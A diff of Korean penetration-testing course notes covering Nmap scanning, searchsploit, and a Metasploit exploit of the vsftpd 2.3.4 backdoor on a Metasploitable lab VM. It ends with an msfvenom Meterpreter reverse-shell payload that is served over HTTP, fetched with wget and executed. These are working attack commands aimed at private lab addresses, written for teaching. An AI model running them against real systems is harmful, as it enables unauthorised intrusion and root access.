@@ -87,9 +87,10 @@
   - [2. 포트의 개념과 중요성](#2-포트의-개념과-중요성)
     - [2.1 포트란](#21-포트란)
     - [2.2 포트 점검이 중요한 이유](#22-포트-점검이-중요한-이유)
-      - [kali-linux 포트 스캔 실습](#kali-linux-포트-스캔-실습)
+      - [Kali Linux 포트 스캔 실습](#kali-linux-포트-스캔-실습)
+        - [참고](#참고)
   - [3. TCP 3-way Handshake](#3-tcp-3-way-handshake)
-      - [kali-linux Connect 스캔 실습](#kali-linux-connect-스캔-실습)
+      - [Kali Linux Connect 스캔 실습](#kali-linux-connect-스캔-실습)
   - [4. Port 분류 체계](#4-port-분류-체계)
     - [4.1 주요 Well-Known 포트](#41-주요-well-known-포트)
   - [5. Nmap 주요 옵션](#5-nmap-주요-옵션)
@@ -97,16 +98,35 @@
     - [5.2 스캔 기법(포트 상태를 확인하는 방식)](#52-스캔-기법포트-상태를-확인하는-방식)
     - [5.3 정보 수집 강화](#53-정보-수집-강화)
       - [`-sV` 옵션 실습](#-sv-옵션-실습)
-      - [`-O` 옵션 실습](#-o-옵션-실습)
-      - [`-A` 옵션 실습](#-a-옵션-실습)
+      - [`-O` (OS Detection) 옵션 실습](#-o-os-detection-옵션-실습)
+      - [`-A` (Aggressive Scan) 옵션 실습](#-a-aggressive-scan-옵션-실습)
       - [NSE 기본 스크립트](#nse-기본-스크립트)
     - [5.4 속도·은닉](#54-속도은닉)
     - [5.5 결과 저장·디버깅](#55-결과-저장디버깅)
+      - [전체 실습 흐름 정리](#전체-실습-흐름-정리)
       - [`-oX` 실습](#-ox-실습)
       - [`searchsploit` 실습](#searchsploit-실습)
-      - [`msfconsole` 실습](#msfconsole-실습)
-        - [도구 없이 수동 침투하기](#도구-없이-수동-침투하기)
-      - [reverse shell 페이로드 생성 실습](#reverse-shell-페이로드-생성-실습)
+      - [Metasploit Framework(MSF)를 활용한 취약점 자동 공격 실습](#metasploit-frameworkmsf를-활용한-취약점-자동-공격-실습)
+        - [MSF 콘솔 실행](#msf-콘솔-실행)
+        - [MSFConsole을 활용한 vsftpd 2.3.4 백도어 익스플로잇 모듈 검색](#msfconsole을-활용한-vsftpd-234-백도어-익스플로잇-모듈-검색)
+        - [익스플로잇 과정을 와이어샤크로 확인](#익스플로잇-과정을-와이어샤크로-확인)
+      - [Wireshark를 활용한 백도어 동작 분석](#wireshark를-활용한-백도어-동작-분석)
+      - [**Metasploit Framework(MSF)를 활용한 수동 공격**](#metasploit-frameworkmsf를-활용한-수동-공격)
+        - [사전 준비](#사전-준비)
+        - [**Telnet을 이용한 FTP 백도어 트리거 전송**](#telnet을-이용한-ftp-백도어-트리거-전송)
+        - [**Telnet을 이용한 백도어 포트 연결 확인**](#telnet을-이용한-백도어-포트-연결-확인)
+      - [**MSFvenom을 활용한 Meterpreter 리버스 셸(Reverse Shell) 연결 실습**](#msfvenom을-활용한-meterpreter-리버스-셸reverse-shell-연결-실습)
+        - [사전 작업](#사전-작업)
+        - [**MSFvenom을 이용한 리버스 셸(Reverse Shell) 페이로드 생성**](#msfvenom을-이용한-리버스-셸reverse-shell-페이로드-생성)
+        - [**Python을 이용한 임시 HTTP 웹 서버 실행**](#python을-이용한-임시-http-웹-서버-실행)
+        - [칼리 리눅스 접속](#칼리-리눅스-접속)
+        - [MSF 콘솔에서 익스플로잇 실행](#msf-콘솔에서-익스플로잇-실행)
+        - [추가 MSF콘솔 오픈](#추가-msf콘솔-오픈)
+        - [리버스 셸 핸들러의 수신 IP 주소 및 포트 설정 확인](#리버스-셸-핸들러의-수신-ip-주소-및-포트-설정-확인)
+        - [Metasploit의 핸들러가 실행되면서 다음과 같은 메시지가 출력된다.](#metasploit의-핸들러가-실행되면서-다음과-같은-메시지가-출력된다)
+        - [Metasploit의 핸들러가 실행되면서 다음과 같은 메시지가 출력된다.](#metasploit의-핸들러가-실행되면서-다음과-같은-메시지가-출력된다-1)
+        - [**대상 시스템에서 리버스 셸 페이로드 실행**](#대상-시스템에서-리버스-셸-페이로드-실행)
+        - [리버스 TCP 연결 수립 및 Meterpreter 세션 생성 확인](#리버스-tcp-연결-수립-및-meterpreter-세션-생성-확인)
   - [6. 스캔 결과 상태값 해석](#6-스캔-결과-상태값-해석)
   - [7. Nmap 실습](#7-nmap-실습)
 - [📜 **Nmap NSE**★](#-nmap-nse)
@@ -120,6 +140,11 @@
   - [**4. NSE 실습**](#4-nse-실습)
     - [metasploitable2 침투 실습](#metasploitable2-침투-실습)
     - [연습문제](#연습문제)
+      - [1. bee-box 대상으로 포트 스캔](#1-bee-box-대상으로-포트-스캔)
+      - [2. FTP 서비스에서 알려진 취약점이 있는지](#2-ftp-서비스에서-알려진-취약점이-있는지)
+      - [3. FTP 서비스에 익명으로 로그인이 가능한지.?](#3-ftp-서비스에-익명으로-로그인이-가능한지)
+      - [4. 익명 로그인이 가능하다면 읽고 쓰기가 가능한지.](#4-익명-로그인이-가능하다면-읽고-쓰기가-가능한지)
+      - [webshell 업로드하기](#webshell-업로드하기)
 - [🖥️ **웹 서비스 이해**](#️-웹-서비스-이해)
   - [**1. 웹 서비스란 무엇인가**](#1-웹-서비스란-무엇인가)
   - [**2. 웹의 기본 구성 요소**](#2-웹의-기본-구성-요소)
@@ -182,7 +207,7 @@
 
 # ⚙️ 환경 구성
 
-1. kali-linux ram 용량 4GB로 설정<br>
+1. Kali Linux ram 용량 4GB로 설정<br>
     ![1797383751756](image/application_security/1797383751756.png)
 2. 네트워크 설정 초기화 
     - Edit > Virtual Network Editor<br>
@@ -971,7 +996,7 @@ GOOGLE LLC (조직)
 - Chrome/Firefox 확장 프로그램으로 제공
     - [Chrome 확장](https://chromewebstore.google.com/detail/wappalyzer-technology-pro/gppongmhjkpfnbhagpmjfkannfbllamg?pli=1)
     - [Firefox 확장](https://addons.mozilla.org/en-US/firefox/addon/wappalyzer/)
-        - kali-linux에 확장 추가<br>
+        - Kali Linux에 확장 추가<br>
             ![1797400520550](image/application_security/1797400520550.png)
             - metasploitable에서 확인<br>
                 ![1797400589536](image/application_security/1797400589536.png)
@@ -1205,7 +1230,7 @@ Allow : /.well-known/privacy-sandbox-attestations.json
 ## **8. 비박스(bWAPP) 사례 퀴즈**
 
 1. bWAPP 서비스의 robots.txt 파일에 접근하여 정보 수집
-   - kali-linux > bWAPP으로 이동
+   - Kali Linux > bWAPP으로 이동
    - http://192.168.189.130/bWAPP/robots.txt
         ```
         User-agent: GoodBot
@@ -1376,9 +1401,11 @@ webcam has_screenshot:"true"
 - 공격자 입장: 버전 정보를 최대한 많이 얻어야 정확한 공격 코드 확인 가능 (취약점은 있어도 버전을 모르면 수천 개의 공격 코드를 무작정 시도해야 함)
 - 방어자 입장: 반대로 서비스·버전 정보를 최대한 숨겨야 함 
 
-#### kali-linux 포트 스캔 실습
+#### Kali Linux 포트 스캔 실습
 
-1. metasploitable 환경 포트 스캔!<br>
+이번 실습에서는 Kali Linux에서 Nmap을 이용하여 Metasploitable을 대상으로 포트 스캔을 수행한다. Nmap은 대상 시스템의 각 포트에 패킷을 전송하고 응답을 분석하여 포트의 개방 여부를 판단한다. 스캔이 완료되면 열린 포트 목록과 각 포트에 해당하는 서비스 정보를 확인할 수 있다.
+
+- metasploitable 환경 포트 스캔!<br>
     ![1797467788969](image/application_security/1797467788969.png)
     - 1,000개의 포트를 스캔했다. 포트는 1번부터 65535번까지 존재한다.
     - 실제로는 80 또는 443만 열려있을 것이다.
@@ -1388,6 +1415,23 @@ webcam has_screenshot:"true"
 
         - metasploitable: `192.168.189.129`
         - bWAPP(bee box): `192.168.189.130`
+
+##### 참고
+
+**포트 스캔의 목적**
+
+포트 스캔(Port Scanning)은 대상 시스템에서 접근 가능한 포트와 서비스의 상태를 확인하는 작업임.
+
+**주요 보안 점검 항목**
+
+- 관리자가 인지하지 못한 개방 포트 확인
+- 개발 및 테스트 과정에서 개방된 불필요한 포트 확인
+- 사용하지 않는 서비스의 실행 여부 확인
+- 관리용 서비스의 외부 노출 여부 확인
+- 방화벽 및 접근 통제 정책의 적절성 확인
+- 서비스의 외부 공격 표면(Attack Surface) 파악
+
+포트가 개방되어 있다는 사실만으로 취약점이라고 판단할 수는 없으며, 서비스의 운영 목적과 접근 통제 정책, 보안 설정 등을 종합적으로 검토해야 함.
 
 ## 3. TCP 3-way Handshake
 
@@ -1410,20 +1454,29 @@ Nmap의 대표 스캔 기법인 SYN 스캔과 Connect 스캔의 차이는 **TCP 
 - 포트가 **닫혀 있는 경우**: 서버가 SYN에 대해 **RST(+ACK)** 로 응답 (거부)
 - 포트가 **필터링(방화벽)되어 있는 경우**: 응답이 아예 없거나 ICMP 도달불가 메시지가 옴
 
-#### kali-linux Connect 스캔 실습
+#### Kali Linux Connect 스캔 실습
 
-![1797468211901](image/application_security/1797468211901.png)
+**Wireshark를 활용한 TCP Connect Scan 분석**
 
-- `tcp.port==80` 필터 적용<br>
-    ![1797468257097](image/application_security/1797468257097.png)
-    - 포트가 열려 있는 것을 확인하고 [RST, ACT]로 바로 연결을 끊어버렸다.
-- `tcp.port==79` 필터 적용<br>
-    ![1797468315081](image/application_security/1797468315081.png)
-    - 79번 포트는 닫혀 있다.
+**패킷 캡처 절차**
 
-![1797468483011](image/application_security/1797468483011.png)
-- 마지막 ACK를 확인하지 않고 RST로 연결을 끊었다.
-- nmap은 35990 포트를 열어 놓았고, 35990 포트는 Registered Port이다.
+1. Kali Linux에서 Wireshark 실행
+2. 실습에 사용하는 네트워크 인터페이스 `eth0` 선택
+3. 패킷 캡처 시작<br>
+    ![1797468211901](image/application_security/1797468211901.png)
+4. 터미널에서 TCP Connect Scan 실행
+5. 패킷 캡처 종료
+6. 디스플레이 필터를 적용하여 패킷 분석
+    - `tcp.port==80` 필터 적용<br>
+        ![1797468257097](image/application_security/1797468257097.png)
+        - 포트가 열려 있는 것을 확인하고 [RST, ACT]로 바로 연결을 끊어버렸다.
+    - `tcp.port==79` 필터 적용<br>
+        ![1797468315081](image/application_security/1797468315081.png)
+        - 79번 포트는 닫혀 있다.
+ 
+    ![1797468483011](image/application_security/1797468483011.png)
+    - 마지막 ACK를 확인하지 않고 RST로 연결을 끊었다.
+    - nmap은 35990 포트를 열어 놓았고, 35990 포트는 Registered Port이다.
 
 ## 4. Port 분류 체계
 
@@ -1494,11 +1547,19 @@ IANA(국제 인터넷 표준화 기구) 기준으로 포트 번호(0~65535)는 �
 ![1797468935657](image/application_security/1797468935657.png)
 - 네트워크가 가까이 있어서 금방 걸렸지만, 실무에서 실제 운영중인 서버에 nmap으로 port scan하면 빠르면 1~2시간, 오래 걸리면 8시간 걸린다.
 
-#### `-O` 옵션 실습
+**주요 수집 정보**
+
+- 서비스 프로토콜
+- 서버 소프트웨어 종류
+- 소프트웨어 버전
+- 서비스 배너(Banner) 정보
+- 추가적인 서비스 구성 정보
+
+#### `-O` (OS Detection) 옵션 실습
 
 ![1797470191052](image/application_security/1797470191052.png)
 
-#### `-A` 옵션 실습
+#### `-A` (Aggressive Scan) 옵션 실습
 
 ![1797470157801](image/application_security/1797470157801.png)
 - ftp에 익명 로그인이 허용된 상태이다.
@@ -1530,6 +1591,24 @@ IANA(국제 인터넷 표준화 기구) 기준으로 포트 번호(0~65535)는 �
 | --packet-trace | 송수신되는 패킷을 상세 표시 (패킷 레벨) |
 | --script-trace | NSE 스크립트가 주고받는 데이터 표시 (애플리케이션 레벨) |
 
+#### 전체 실습 흐름 정리
+
+```bash
+Nmap 포트 스캔
+        ↓
+서비스 및 버전 정보 수집
+        ↓
+XML 결과 파일 생성
+        ↓
+SearchSploit 연계 검색
+        ↓
+알려진 취약점 관련 자료 확인
+        ↓
+실제 취약점 존재 여부 검토
+        ↓
+보안 개선 방안 수립
+```
+
 #### `-oX` 실습
 
 - 결과 출력<br>
@@ -1537,102 +1616,242 @@ IANA(국제 인터넷 표준화 기구) 기준으로 포트 번호(0~65535)는 �
 - `mousepad`로 결과 확인<br>
     ![1797471156274](image/application_security/1797471156274.png)
     - xml 형식이라 읽기는 어렵다.
+- html형태로 변환해서 보기<br>
+    ![1797471612283](image/application_security/1797471612283.png)
+    - Nmap으로 수집한 XML 형식의 스캔 결과(`meta_result.xml`)를 `xsltproc` 도구를 이용하여 HTML 형식(`meta_result.html`)으로 변환한다. 이를 통해 웹 브라우저에서 포트 상태, 서비스 종류 및 버전 등의 정보를 보기 쉬운 보고서 형태로 확인할 수 있다.
+    - 명령어: `xsltproc meta_result.xml -o meta_result.html`
+    - pbl 1번 문제에서는 bee-box 대상으로 하면 된다.
 
 #### `searchsploit` 실습
 
 - [exploit-db](https://www.exploit-db.com/)를 오프라인에서 사용할 수 있게 한 게 searchsploit이다.
 
+- Nmap을 통해 확인한 FTP 서비스인 **vsftpd 2.3.4** 버전에 대해 알려진 취약점과 공개된 익스플로잇이 존재하는지 Exploit-DB에서 검색하기 위해 사용한다.
+- 다만 검색 결과가 존재하더라도 실제 대상 시스템에 해당 취약점이 존재한다는 것을 의미하지는 않는다.
+
 ![1797471253562](image/application_security/1797471253562.png)
 - 백도어 관련 취약점을 확인할 수 있다.
 
+Nmap으로 수집한 XML 형식의 스캔 결과(`meta_result.xml`)를 SearchSploit으로 분석하여, 대상 시스템에서 실행 중인 서비스의 종류 및 버전과 관련된 공개 취약점 및 익스플로잇 정보를 Exploit-DB에서 자동으로 검색한다. 즉 `searchsploit --nmap meta_result.xml`은 Nmap으로 수집한 서비스 및 버전 정보를 기반으로 관련 공개 익스플로잇을 자동 검색하는 명령어 이다. 
+
+```bash
+searchsploit --nmap meta_result.xml 
+```
 ![1797471552648](image/application_security/1797471552648.png)
 
-- html형태로 변환해서 보기<br>
-    ![1797471612283](image/application_security/1797471612283.png)
-    - pbl 1번 문제에서는 bee-box 대상으로 하면 된다.
 
-#### `msfconsole` 실습
 
+#### Metasploit Framework(MSF)를 활용한 취약점 자동 공격 실습
+
+##### MSF 콘솔 실행
+
+처음 탭에서 다음과 같이 실행한다. 
+
+```bash
+sudo msfconsole
+```
 ![1797471811007](image/application_security/1797471811007.png)
 
-- metasploitable에서 제공하는 모듈 확인<br>
-    ![1797471960226](image/application_security/1797471960226.png)
+##### MSFConsole을 활용한 vsftpd 2.3.4 백도어 익스플로잇 모듈 검색
 
+Nmap을 통해 확인한 **vsftpd 2.3.4** 버전의 취약점을 검증하기 위해 Metasploit Framework에서 해당 버전과 관련된 익스플로잇 모듈이 존재하는지 검색한다. 검색 결과를 통해 백도어 취약점과 관련된 익스플로잇 모듈이 등록되어 있음을 확인할 수 있다.
+
+![1797471960226](image/application_security/1797471960226.png)
+
+**vsftpd 2.3.4 백도어 익스플로잇 모듈 선택**
+
+검색 결과에서 0번에 해당하는 vsftpd 2.3.4 백도어 익스플로잇 모듈을 선택한다. 모듈이 정상적으로 선택되면 MSFConsole의 프롬프트가 해당 모듈명으로 변경된다.<br>
+![1797472056777](image/application_security/1797472056777.png)
 - 모듈 선택하는 방법<br>
-    ![1797472056777](image/application_security/1797472056777.png)
     - 번호 지정: 번호를 사용하기 위해서는 반드시 search과정이 앞에 이루어져야 한다.
     - 이름 입력
 
-- 공격 모듈이 사용하는 옵션들을 볼 수 있다.<br>
-    ![1797472139381](image/application_security/1797472139381.png)
+**익스플로잇 모듈의 설정 옵션 확인**
+
+`show options` 명령어를 통해 선택한 익스플로잇 모듈의 설정 항목과 현재 설정값(Current Setting), 필수 설정 여부(Required), 각 옵션의 설명(Description)을 확인한다.<br>
+![1797472139381](image/application_security/1797472139381.png)
     - Required yes된 부분은 필수로 적어줘야 한다.
     - RPORT가 다르면 포트 번호를 맞춰줘야 한다.
     - RHOSTS에는 공격대상(metasploitable)의 IP를 입력해주면 된다.
-        - 공격하는 대상들을 여러 개 지정할 수 있기 때문에 RHOSTS이다. 
-    - 공격 대상 지정하기<br>
-        ![1797472338541](image/application_security/1797472338541.png)
-- 공격 실시하기<br>
-    ![1797472429052](image/application_security/1797472429052.png)
-    - 공격을 여러번 해야 하는 경우도 있다.
-    - `id` 입력
-    - `ip a` 입력
-    - pwd 입력하면 root directory에 있는 것을 알 수 있다.<br>
-        ![1797472498793](image/application_security/1797472498793.png)
-    - root 권한이 아니면 권한 상승을 하는 공격을 진행할 수도 있다.
-    - 세션 종료하기: `exit`<br>
-        ![1797472589620](image/application_security/1797472589620.png)
-- wireshark로 기록 확인하기<br>
-    ![1797472720999](image/application_security/1797472720999.png)
-    - ftp 프로토콜 검색하기<br>
-        ![1797472745780](image/application_security/1797472745780.png)
-    - 패킷 우클릭 > `Follow` > `TCP Stream`<br>
-        ![1797472790503](image/application_security/1797472790503.png)
-        - 아이디 입력할 때 해피페이스를 사용하면 백도어 실행해서 6200번 포트가 열린다.<br>
-            ![1797473567945](image/application_security/1797473567945.png)
+        - 공격하는 대상들을 여러 개 지정할 수 있기 때문에 RHOSTS이다.
 
-##### 도구 없이 수동 침투하기
+**대상 시스템 IP 주소 설정 및 확인**
 
-- 이전 도구를 사용해서 침투한 것은 꼭 exit해야 한다.
-- 새로운 터미널 탭 실행: `File` > `New Tab`
-- 탭 더블 클릭해서 이름 변경: msfconsole
-- telnet으로 21포트에 공격<br>
-    ![1797473922422](image/application_security/1797473922422.png)
-- telnet 명령어로 6200 포트에 접근하려고 하면 접근 거부가 뜬다.<br>
-    ![1797474020493](image/application_security/1797474020493.png)
-- user id 아무거나 입력 후 해피페이스 `:)` 필수 입력
-- password pass 입력 후 아무거나 입력
-    ![1797474123111](image/application_security/1797474123111.png)
-- 지금은 6200포트로 연결이 된다.<br>
-    ![1797474145880](image/application_security/1797474145880.png)
+익스플로잇 모듈의 대상 호스트를 나타내는 `RHOSTS` 항목에 실습 대상 시스템인 Metasploitable의 IP 주소가 설정되었으며, `show options`를 통해 설정값이 정상적으로 반영되었음을 확인한다.
 
+![1797472338541](image/application_security/1797472338541.png)
+
+**vsftpd 2.3.4 백도어 취약점 검증 및 관리자 권한 획득 확인**
+
+익스플로잇 실행 결과, 대상 시스템의 백도어를 통해 명령어 셸(Command Shell) 세션이 생성되었다. `id` 명령어의 실행 결과가 `uid=0(root) gid=0(root)`로 출력되어 대상 시스템의 최고 관리자(root) 권한을 획득했음을 확인하였다.
+
+![1797472429052](image/application_security/1797472429052.png)
+
+- 공격을 여러번 해야 하는 경우도 있다.
+- `id` 입력
+- `ip a` 입력
+- pwd 입력하면 root directory에 있는 것을 알 수 있다.<br>
+    ![1797472498793](image/application_security/1797472498793.png)
+- root 권한이 아니면 권한 상승을 하는 공격을 진행할 수도 있다.
+- 세션 종료하기: `exit`<br>
+    ![1797472589620](image/application_security/1797472589620.png)
+
+##### 익스플로잇 과정을 와이어샤크로 확인
+
+와이어샤크를 실행 한 후 다시 익스플로잇을 반복한다.
+
+**Wireshark를 통한 vsftpd 2.3.4 백도어 공격 패킷 분석**
+
+Wireshark의 **Follow TCP Stream** 기능을 이용하여 FTP 클라이언트와 서버 간의 통신 내용을 확인한 화면이다. 
+
+![1797472720999](image/application_security/1797472720999.png)
+
+사용자 이름에 포함된 `:)`는 스마일리 페이스(Smiley Face)로, 악성 코드가 삽입된 vsftpd 2.3.4 배포본에서 백도어를 활성화하는 특수 문자열이다.
+
+해당 패킷을 통해 백도어 취약점을 이용한 공격 시도를 확인할 수 있으며, FTP 프로토콜의 특성상 사용자 이름과 비밀번호가 암호화되지 않은 평문으로 전송되는 것도 확인할 수 있다.
+
+**💡Follow TCP Stream의 개념**
+
+Wireshark의 Follow TCP Stream은 동일한 TCP 연결에서 송수신된 데이터를 재구성하여 클라이언트와 서버 간의 통신 내용을 연속적으로 확인할 수 있는 기능임.
+
+개별 패킷을 하나씩 분석하지 않고 전체 요청 및 응답 흐름을 확인할 수 있음.
+
+**사용 방법**
+
+1. Wireshark에서 분석할 FTP 패킷 선택<br>
+    ![1797472745780](image/application_security/1797472745780.png)
+2. 해당 패킷에서 마우스 오른쪽 버튼 클릭 → **Follow → TCP Stream** 선택<br>
+    ![1797472790503](image/application_security/1797472790503.png)
+3. 재구성된 클라이언트와 서버 간 통신 내용 확인
+
+#### Wireshark를 활용한 백도어 동작 분석
+
+![1797527995686](image/application_security/1797527995686.png)
+
+**① FTP 서비스 접속 및 로그인 요청**
+
+Kali Linux에서 대상 시스템인 Metasploitable의 FTP 서비스(TCP 21번 포트)에 접속한다. 로그인 과정에서 사용자 이름에 특수 문자열인 `:)`(Smiley Face)이 포함된 인증 요청이 전송된다. 해당 문자열은 백도어를 활성화하는 트리거(Trigger) 역할을 한다.
+
+**② 백도어 코드 실행**
+
+악성 코드가 삽입된 vsftpd 2.3.4 배포본은 사용자 이름에 포함된 특수 문자열을 감지하면 내부에 숨겨진 백도어 코드를 실행한다.
+
+**③ TCP 6200번 포트 활성화**
+
+백도어 코드가 실행되면 대상 시스템에서 TCP 6200번 포트가 활성화되고 외부 연결을 대기하는 LISTEN 상태로 전환된다.
+
+**④ 백도어 포트를 통한 TCP 연결 수립**
+
+Kali Linux와 대상 시스템의 TCP 6200번 포트 사이에 새로운 TCP 연결이 수립된다. 이처럼 대상 시스템이 특정 포트를 열고 외부의 연결을 대기하는 방식을 **바인드 셸(Bind Shell)**이라고 한다.
 - bind shell: 공격자가 피해자에게 연결하는 것이다.
     - 실제는 방화벽이 있기 때문에 공격자가 침투해서 피해자에게 접근하는 것은 어렵다.
 - reverse shell: 피해자가 공격자에게 연결을 시도하게 끔 하는 것이다.
     - 실제로는 공격자가 피해자에게 악성코드를 전달한다. 악성코드를 피해자가 실행시키게 해서 공격자에게 연결을 시도하게 만드는 것이다.
 
-#### reverse shell 페이로드 생성 실습
+**⑤ 관리자 권한의 셸 세션 생성**
 
-- 칼리리눅스 아이피 주소의 7777번 포트로 연결하는 악성파일 제작해서 reverse_tcp 연결 시도<br>
-    ![1797474903726](image/application_security/1797474903726.png)
-    ```bash
-    sudo msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=kali_ip LPORT=7777 -f elf > backdoor.elf
-    ```
-    - LHOST에는 kali-linux ip 주소
+TCP 연결이 수립되면 대상 시스템의 명령어 셸(Command Shell) 세션이 생성된다. 해당 실습에서는 `uid=0(root)`가 확인되었으며, 이를 통해 최고 관리자 권한으로 명령어를 실행할 수 있는 상태임을 확인하였다.
+
+![1797473567945](image/application_security/1797473567945.png)
+
+#### **Metasploit Framework(MSF)를 활용한 수동 공격**
+
+##### 사전 준비
+
+이전 도구를 사용해서 침투한 것은 꼭 exit해야 한다.
+터미널 창 세번 째 탭에서 다음과 같이 입력한니다. 
+
+```bash
+telnet 192.168.189.129 6200
+```
+
+백도어 셸 세션이 종료되면서 TCP 6200번 포트가 더 이상 연결 대기(LISTEN) 상태를 유지하지 않는 것으로 추정할 수 있다.<br>
+![1797474020493](image/application_security/1797474020493.png)
+- telnet 명령어로 6200 포트에 접근하려고 하면 접근 거부가 뜬다.
+
+##### **Telnet을 이용한 FTP 백도어 트리거 전송**
+
+Telnet을 이용하여 대상 시스템의 FTP 서비스(TCP 21번 포트)에 접속한다. 사용자 이름에 백도어를 활성화하는 특수 문자열인 `:)`가 포함된 로그인 요청을 전송한 후 비밀번호를 입력한다.
+- 새로운 터미널 탭 실행: `File` > `New Tab`
+- 탭 더블 클릭해서 이름 변경: msfconsole
+- telnet으로 21포트에 공격<br>
+    ![1797473922422](image/application_security/1797473922422.png)
+- user id 아무거나 입력 후 해피페이스 `:)` 필수 입력
+- password pass 입력 후 아무거나 입력
+    ![1797474123111](image/application_security/1797474123111.png)
+
+해당 과정은 앞서 Metasploit에서 자동으로 수행했던 FTP 백도어 트리거 전송 과정을 수동으로 재현한 것이다.
+
+##### **Telnet을 이용한 백도어 포트 연결 확인**
+
+```bash
+telnet 192.168.189.129 6200
+```
+![1797474145880](image/application_security/1797474145880.png)
+FTP 로그인 요청 이후 대상 시스템의 TCP 6200번 포트에 대한 연결 상태를 확인한 결과, `Connected to 192.168.38.129.` 메시지가 출력되었다.
+
+앞서 `Connection refused`가 발생했던 포트에 정상적으로 TCP 연결이 수립된 것을 통해 백도어가 활성화된 정황을 확인할 수 있다.
+
+#### **MSFvenom을 활용한 Meterpreter 리버스 셸(Reverse Shell) 연결 실습**
+
+##### 사전 작업
+
+기존 연결을 모두 종료한다. MSF 콘솔도 종료한다. 
+
+##### **MSFvenom을 이용한 리버스 셸(Reverse Shell) 페이로드 생성**
+
+Kali Linux에서 네트워크 인터페이스의 IP 주소를 확인한 후, Metasploit Framework에서 제공하는 MSFvenom을 이용하여 Linux 환경에서 동작하는 리버스 TCP 방식의 Meterpreter 페이로드를 ELF 파일 형태로 생성한다.
+```bash
+sudo msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=kali_ip LPORT=7777 -f elf > backdoor.elf
+```
+- LHOST에는 Kali Linux ip 주소
+
+![1797474903726](image/application_security/1797474903726.png)
+- Kali Linux 아이피 주소의 7777번 포트로 연결하는 악성파일 제작해서 reverse_tcp 연결 시도<br>
+
 - 파일 생성확인<br>
-    ![1797475057162](image/application_security/1797475057162.png)    
-- 칼리 리눅스를 웹 서버로 실행 - backdoor.elf 파일을 피해자에게 배포하기 위해서 실행함<br>
-    ![1797475090753](image/application_security/1797475090753.png)
-    - kali-linux를 하나의 웹 서버로 만든 것이다.
+    ![1797475057162](image/application_security/1797475057162.png)
+
+##### **Python을 이용한 임시 HTTP 웹 서버 실행**
+
+마지막 탭에서 작업 하고 해당 내용을 유지한다. 
+
+`sudo python -m http.server`는 Python에서 기본으로 제공하는 HTTP 서버 모듈을 실행하여 현재 디렉터리의 파일을 HTTP 방식으로 공유하기 위한 명령어이다. Kali Linux를 하나의 웹 서버로 만들어서 backdoor.elf 파일을 피해자에게 배포하기 위해서 실행했다.
+
+```bash
+sudo python -m http.server
+```
+![1797475090753](image/application_security/1797475090753.png)
+
+##### 칼리 리눅스 접속
+
+브라우저에서 칼리 리눅스로 아래와 같이 접속한다.<br>
+![1797481955041](image/application_security/1797481955041.png)
 - 칼리리눅스에서 실행한 웹 서버 접근(8000번 포트) - 정상 실행되었는지 확인<br>
-    ![1797481955041](image/application_security/1797481955041.png)
-- 메타스플로잇터블2에 배포할 backdoor.elf 파일 링크 복사해서 접근하면 다운로드 되는 것 확인<br>
-    ![1797482046839](image/application_security/1797482046839.png)
-- backdoor.elf 우클릭 > copy link > 다운로드() > msfconsole로 돌아와서 exploit 확인
-    ![1797475676029](image/application_security/1797475676029.png)
-    - metasploitable에서 돌아가는 동작이다.
+
+파일 리스트 중에서 backdoor.elf의 링크 주소를 복사한다. 
+![1797482046839](image/application_security/1797482046839.png)
+- 복사한 링크 주소 예
+    ```bash
+    http://192.168.189.128:8000/backdoor.elf
+    ```
+
+##### MSF 콘솔에서 익스플로잇 실행
+
+아래와 같이 MSF 콘솔을 실행하고  exploit을 완료한다.
+![1797475676029](image/application_security/1797475676029.png)
+  - metasploitable에서 돌아가는 동작이다.
+
+**대상 시스템에서 백도어 파일 다운로드 및 파일 권한 변경 확인**
+
+대상 시스템인 Metasploitable에서 Kali Linux의 HTTP 웹 서버를 통해 backdoor.elf 파일을 다운로드한 화면이다. HTTP 응답 코드 200 OK와 파일 크기(207Bytes)를 통해 다운로드가 정상적으로 완료되었음을 확인할 수 있다.
+
 - msfconsole에서 exploit으로 메타스플로잇터블 침투한 뒤 elf 파일 다운로드
     - 메타스플로잇터블2에 공격자가 제작한 elf 악성 파일 다운로드<br>
         ![1797475744251](image/application_security/1797475744251.png)
+        ```bash
+        wget http://192.168.189.128:8000/backdoor.elf
+        ```
     - ls 명령어로 확인<br>
         ![1797475825602](image/application_security/1797475825602.png)
 
@@ -1643,28 +1862,95 @@ IANA(국제 인터넷 표준화 기구) 기준으로 포트 번호(0~65535)는 �
     - 권한 부여 결과 확인<br>
         ![1797475977255](image/application_security/1797475977255.png)
         - 핵심은 파일의 실행 권한이다.
-- kali-linux 7777에 연결
+- Kali Linux 7777에 연결
     ```bash
     ./backdoor.elf
     ```
-- kali-linux에 7777포트를 열어야 한다.
+
+##### 추가 MSF콘솔 오픈
+
+터미널 탭을 추가하여 MSF콘솔을  오픈하고 익스플로잇을 실행합니다
+
+**별도의 MSFConsole을 실행하는 이유**
+
+리버스 셸(Reverse Shell)은 대상 시스템에서 공격자 시스템으로 연결을 요청하는 방식이다. 따라서 대상 시스템에서 백도어를 실행하는 세션과 외부에서 들어오는 연결을 수신하는 세션의 역할을 분리하여 관리한다.
+
+| 구분 | 역할 |
+| --- | --- |
+| 기존 MSFConsole | 대상 시스템에 연결된 기존 셸 세션 관리 |
+| 별도의 MSFConsole | 리버스 셸 연결 요청 수신 및 신규 세션 관리 |
+
+- Kali Linux에 7777포트를 열어야 한다.
     - 새로운 탭에 `sudo msfconsole`<br>
         ![1797482660468](image/application_security/1797482660468.png)
         - 베너 없이 실행하고 싶으면 `sudo msfconsole -q`
-    - handler 실행<br>
-        ![1797482780631](image/application_security/1797482780631.png)
-    - 옵션 보기<br>
-        ![1797482833174](image/application_security/1797482833174.png)
-    - 7777 포트 열기<br>
-        ![1797482931026](image/application_security/1797482931026.png)
-    - PAYLOAD 설정
-        ![1797483064846](image/application_security/1797483064846.png)
-        - 옵션 설정할 때는 제대로 적용이 되었는지 항상 show options로 계속 확인하는 습관을 가지는 것이 좋다.
-    - 실행<br>
-        ![1797483126307](image/application_security/1797483126307.png)
-    - msfconsole 탭에서 `./backdoor.elf` 입력
-    - 세션 연결 확인<br>
-        ![1797483431699](image/application_security/1797483431699.png)
+
+**리버스 셸 연결을 위한 핸들러(Handler) 모듈 선택 및 설정 확인**
+
+별도의 MSFConsole에서 리버스 셸 연결 요청을 수신하고 세션을 관리하는 `exploit/multi/handler` 모듈을 선택한 후, `show options` 명령어를 통해 현재 설정값과 필수 설정 항목을 확인한다.
+
+```bash
+use exploit/multi/handler
